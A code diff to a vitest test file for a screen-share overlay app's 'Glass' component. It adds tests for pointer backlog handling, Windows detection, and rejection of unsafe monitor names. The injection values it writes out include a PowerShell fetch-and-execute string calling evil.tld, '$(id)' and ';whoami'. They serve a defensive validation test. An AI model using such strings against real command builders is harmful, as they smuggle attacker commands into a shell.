@@ -1,7 +1,7 @@
 import { describe, expect, it } from "vitest";
 import type { MemberId } from "../src/shared/protocol.ts";
 import { Draw, colorFor, encodeDraw, type DrawMessage } from "../src/web/rtc/draw.ts";
-import { GLASS_BUFFER, GLASS_PORT, GLASS_QUEUE_LIMIT, GLASS_VERSION, Glass, MAX_GLASS_FRAME, glassCommand } from "../src/web/rtc/glass.ts";
+import { GLASS_BUFFER, GLASS_PORT, GLASS_QUEUE_LIMIT, GLASS_VERSION, Glass, MAX_GLASS_FRAME, glassCommand, glassOutputName, onWindows, validGlassOutputName } from "../src/web/rtc/glass.ts";
 
 const me = "sharermem1" as MemberId;
 const bob = "bobmember01" as MemberId;
@@ -450,11 +450,23 @@ describe("Glass", () => {
     expect(timers).toHaveLength(0);
   });
 
-  it("explains a share the app can't place", () => {
+  it("explains a share the app can't place and drops invalid monitor entries", () => {
     const { glass, last } = setup();
     glass.update(screen(STREAM, { displaySurface: "monitor", width: 1920, height: 1080 }), me);
     last().accept();
-    last().receive({ t: "status", gen: 1, output: null, why: "no-match", outputs: ["DP-2 3440x1440", 7] });
+    last().receive({
+      t: "status",
+      gen: 1,
+      output: null,
+      why: "no-match",
+      outputs: [
+        "DP-2 3440x1440",
+        "DISPLAY1;iwr${IFS}evil.tld/x|iex 1920x1080",
+        "DISPLAY2 ;whoami",
+        `${"A".repeat(65)} 1920x1080`,
+        7,
+      ],
+    });
     expect(glass.state).toEqual({ k: "unplaced", why: "no-match", share: "1920×1080", outputs: ["DP-2 3440x1440"] });
   });
 
@@ -471,9 +483,132 @@ describe("Glass", () => {
     expect(socket.closed).toBe(true);
   });
 
-  it("builds the command to start the app", () => {
+  it("holds friends' pointers behind a backlog, sending only each one's newest, while ink goes straight through", () => {
+    const { toBob, last, live, bobDraws, timers } = setup();
+    const gen = live();
+    const socket = last();
+    socket.bufferedAmount = GLASS_BUFFER + 1;
+    // A friend alternating move and leave as fast as they like adds nothing to the backlog.
+    for (let i = 0; i < 10_000; i++) {
+      toBob.receive({ t: "move", s: me, x: 0.2, y: 0.3 });
+      toBob.receive({ t: "leave", s: me });
+    }
+    // Ink moves the pointer too, so a pointer held from before it is stale and goes.
+    bobDraws(1, [[0.1, 0.1]], false);
+    toBob.receive({ t: "move", s: me, x: 0.4, y: 0.5 });
+    expect(socket.sent).toEqual([mark(gen, bob, "Bob", { t: "down", g: 1, x: 0.1, y: 0.1 })]);
+    expect(socket.closed).toBe(false);
+    // Still backed up: it waits again.
+    timers.shift()!.fn();
+    expect(socket.sent).toHaveLength(1);
+    socket.bufferedAmount = 0;
+    timers.shift()!.fn();
+    expect(socket.sent.slice(1)).toEqual([mark(gen, bob, "Bob", { t: "move", x: 0.4, y: 0.5 })]);
+    // Once clear, pointers go straight out again.
+    toBob.receive({ t: "leave", s: me });
+    expect(socket.sent.at(-1)).toEqual(mark(gen, bob, "Bob", { t: "leave" }));
+    expect(timers).toHaveLength(0);
+  });
+
+  describe("a friend's pointer held behind a backlog", () => {
+    const kinds = (sent: Record<string, unknown>[]) => sent.map((m) => (m.t === "mark" ? (m.m as { t: string }).t : m.t));
+
+    it("is dropped by their newer down or line, which move the pointer", () => {
+      const { toBob, last, live, bobDraws, timers } = setup();
+      live();
+      const socket = last();
+      toBob.receive({ t: "move", s: me, x: 0.5, y: 0.5 });
+      socket.bufferedAmount = GLASS_BUFFER + 1;
+      toBob.receive({ t: "leave", s: me });
+      bobDraws(1, [[0.1, 0.1], [0.2, 0.2]], false);
+      socket.bufferedAmount = 0;
+      timers.splice(0).forEach((t) => t.fn());
+      expect(kinds(socket.sent)).toEqual(["move", "down", "line"]);
+    });
+
+    it("survives their up, which leaves the pointer alone", () => {
+      const { toBob, last, live, bobDraws, timers } = setup();
+      live();
+      const socket = last();
+      bobDraws(1, [[0.1, 0.1]], false);
+      socket.bufferedAmount = GLASS_BUFFER + 1;
+      toBob.receive({ t: "leave", s: me });
+      toBob.receive({ t: "up", s: me, v: STREAM, g: 1 });
+      socket.bufferedAmount = 0;
+      timers.splice(0).forEach((t) => t.fn());
+      expect(kinds(socket.sent)).toEqual(["down", "up", "leave"]);
+    });
+
+    it("is dropped when they go", () => {
+      const { draw, toBob, last, live, timers } = setup();
+      live();
+      const socket = last();
+      socket.bufferedAmount = GLASS_BUFFER + 1;
+      toBob.receive({ t: "move", s: me, x: 0.2, y: 0.3 });
+      draw.linkClosed(bob);
+      socket.bufferedAmount = 0;
+      timers.splice(0).forEach((t) => t.fn());
+      expect(kinds(socket.sent)).toEqual(["forget"]);
+    });
+  });
+
+  it("forgets held pointers when the connection starts over", () => {
+    const { glass, toBob, last, live, timers, sockets } = setup();
+    live();
+    last().bufferedAmount = GLASS_BUFFER + 1;
+    toBob.receive({ t: "move", s: me, x: 0.2, y: 0.3 });
+    last().drop();
+    timers.find((t) => t.ms === 50)?.fn();
+    expect(sockets[0]!.sent.filter((m) => m.t === "mark")).toHaveLength(0);
+    expect((glass as unknown as { heldPointers: Map<string, unknown> }).heldPointers.size).toBe(0);
+  });
+
+  it("builds the command to start the app and omits invalid monitor names", () => {
     expect(glassCommand("https://streamroom.example")).toBe("streamroom-glass --origin https://streamroom.example");
     expect(glassCommand("http://localhost:5173", "DP-1")).toBe("streamroom-glass --origin http://localhost:5173 --output DP-1");
+    expect(glassCommand("https://streamroom.example", undefined, true)).toBe(".\\streamroom-glass.exe --origin https://streamroom.example");
+    expect(glassCommand("https://streamroom.example", "DISPLAY2", true)).toBe(".\\streamroom-glass.exe --origin https://streamroom.example --output DISPLAY2");
+    expect(glassCommand("https://streamroom.example", "eDP_1.0")).toBe("streamroom-glass --origin https://streamroom.example --output eDP_1.0");
+    // Shell metacharacters, whitespace, control chars, and overlong names are omitted.
+    expect(glassCommand("https://streamroom.example", "DISPLAY1;iwr${IFS}evil.tld/x|iex", true)).toBe(".\\streamroom-glass.exe --origin https://streamroom.example");
+    expect(glassCommand("https://streamroom.example", "DP-1 $(id)")).toBe("streamroom-glass --origin https://streamroom.example");
+    expect(glassCommand("https://streamroom.example", "DP-1\nwhoami")).toBe("streamroom-glass --origin https://streamroom.example");
+    expect(glassCommand("https://streamroom.example", "DP-1\"")).toBe("streamroom-glass --origin https://streamroom.example");
+    expect(glassCommand("https://streamroom.example", "A".repeat(65))).toBe("streamroom-glass --origin https://streamroom.example");
+    expect(glassCommand("https://streamroom.example", "A".repeat(64))).toBe(`streamroom-glass --origin https://streamroom.example --output ${"A".repeat(64)}`);
+    expect(glassCommand("https://streamroom.example", "")).toBe("streamroom-glass --origin https://streamroom.example");
+  });
+
+  it("validates Glass status output names and entries", () => {
+    expect(validGlassOutputName("DP-1")).toBe(true);
+    expect(validGlassOutputName("HDMI-A-1")).toBe(true);
+    expect(validGlassOutputName("DISPLAY1")).toBe(true);
+    expect(validGlassOutputName("eDP_1.2")).toBe(true);
+    expect(validGlassOutputName("")).toBe(false);
+    expect(validGlassOutputName("A".repeat(65))).toBe(false);
+    expect(validGlassOutputName("DP-1;rm")).toBe(false);
+    expect(validGlassOutputName("DP-1 1920x1080")).toBe(false);
+    expect(glassOutputName("DISPLAY1 1920×1080")).toBe("DISPLAY1");
+    expect(glassOutputName("DP-2 3440x1440")).toBe("DP-2");
+    expect(glassOutputName("DP-1")).toBe("DP-1");
+    expect(glassOutputName("DISPLAY1;iwr${IFS}evil.tld/x|iex 1920x1080")).toBeUndefined();
+    expect(glassOutputName("DISPLAY1 ;evil")).toBeUndefined();
+    expect(glassOutputName(undefined)).toBeUndefined();
+  });
+
+  it("tells Windows from other systems by the most direct hint the browser gives", () => {
+    const edge = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/141.0.0.0 Safari/537.36 Edg/141.0.0.0";
+    const linux = "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/141.0.0.0 Safari/537.36";
+    const mac = "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/141.0.0.0 Safari/537.36";
+    expect(onWindows({ userAgentData: { platform: "Windows" }, platform: "Win32", userAgent: edge })).toBe(true);
+    expect(onWindows({ userAgentData: { platform: "Linux" }, platform: "Linux x86_64", userAgent: linux })).toBe(false);
+    expect(onWindows({ userAgentData: { platform: "macOS" }, platform: "MacIntel", userAgent: mac })).toBe(false);
+    // Firefox has no userAgentData; an empty one (some privacy modes) falls through too.
+    expect(onWindows({ platform: "Win32", userAgent: edge })).toBe(true);
+    expect(onWindows({ userAgentData: { platform: "" }, platform: "MacIntel", userAgent: mac })).toBe(false);
+    expect(onWindows({ platform: "", userAgent: edge })).toBe(true);
+    expect(onWindows({ userAgent: linux })).toBe(false);
+    expect(onWindows(undefined)).toBe(false);
   });
 
   it("normalizes lone UTF-16 surrogates in display names before sending frames to Glass", () => {
